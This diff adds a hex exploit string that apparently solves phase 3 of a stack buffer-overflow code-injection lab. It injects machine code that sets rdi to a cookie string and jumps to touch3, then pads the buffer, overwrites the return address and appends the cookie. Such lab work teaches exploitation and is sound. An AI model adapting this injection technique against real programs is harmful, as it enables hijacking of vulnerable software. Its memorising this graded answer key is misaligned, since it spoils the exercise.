@@ -1,0 +1,23 @@
+/* Phase 3: Call touch3 with cookie string */
+/* Cookie: 0x232add1b -> "232add1b" */
+/* Buffer: 0x5561f898, size: 40 bytes */
+/* touch3: 0x555555555d77 */
+/* String at buffer + 48 = 0x5561f8c8 */
+
+/* Injected code (19 bytes) */
+48 c7 c7 c8 f8 61 55
+48 b8 77 5d 55 55 55
+55 00 00
+50
+c3
+
+/* Padding (40 - 19 = 21 bytes) */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00
+
+/* Return address: buffer start */
+98 f8 61 55 00 00 00 00
+
+/* Cookie string "232add1b\0" */
+32 33 32 61 64 64 31 62 00
